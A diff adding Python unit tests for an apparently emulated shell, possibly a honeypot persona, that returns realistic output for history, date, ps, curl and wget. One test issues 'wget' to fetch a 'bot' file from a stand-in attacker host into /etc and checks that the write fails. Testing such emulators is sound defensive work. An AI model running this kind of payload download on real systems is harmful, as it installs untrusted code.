@@ -206,5 +206,36 @@ class Network(Base):
         self.assertEqual(self.run_cmd("wget -q -O - checkip.amazonaws.com"), sm._PERSONA_PUBLIC_IP)  # [real]
 
 
+class OldCommandFixes(Base):
+    """Issues 1.3-1.8 in PERSONA_ISSUES.md."""
+
+    def test_history_pipes(self):
+        self.assertEqual(len(self.run_cmd("history | tail -3").splitlines()), 3)
+        self.assertEqual(self.run_cmd("history | head -1"), self.run_cmd("history").splitlines()[0])
+
+    def test_date_any_format(self):
+        self.assertEqual(self.run_cmd("date +%Z"), "EET")
+        self.assertRegex(self.run_cmd("date"), r"^\w{3} \w{3} [ \d]\d \d\d:\d\d:\d\d EET \d{4}$")
+        self.assertEqual(self.run_cmd("date -d @0 -u +%F"), "1970-01-01")
+        self.assertEqual(self.run_cmd("date -d garbage"), "date: invalid date ‘garbage’")
+        self.assertIn("Time zone:", self.run_cmd("timedatectl"))
+
+    def test_ps_e_format(self):
+        lines = self.run_cmd("ps -e").splitlines()
+        self.assertEqual(lines[0], "    PID TTY          TIME CMD")
+        self.assertEqual(lines[1].split()[-1], "systemd")
+
+    def test_curl_in_pipelines(self):
+        self.assertEqual(self.run_cmd("curl -s ifconfig.me | wc -c"), str(len(sm._PERSONA_PUBLIC_IP) + 1))
+        self.assertEqual(self.run_cmd("curl -v http://example.com 2>&1 | head -1"), "*   Trying 104.18.26.120:80...")
+
+    def test_wget_agrees_with_curl(self):
+        out = self.run_cmd("wget http://example.com/x.sh")
+        self.assertIn("Length: 0 [application/octet-stream]", out)
+        self.assertIn("‘x.sh’ saved [0/0]", out)
+        self.assertIn("Cannot write to ‘/etc/bot’", self.run_cmd("wget -q http://evil.com/bot -O /etc/bot"))
+        self.assertIn("failed: Connection refused.", self.run_cmd("wget http://127.0.0.1/x"))
+
+
 if __name__ == "__main__":
     unittest.main()
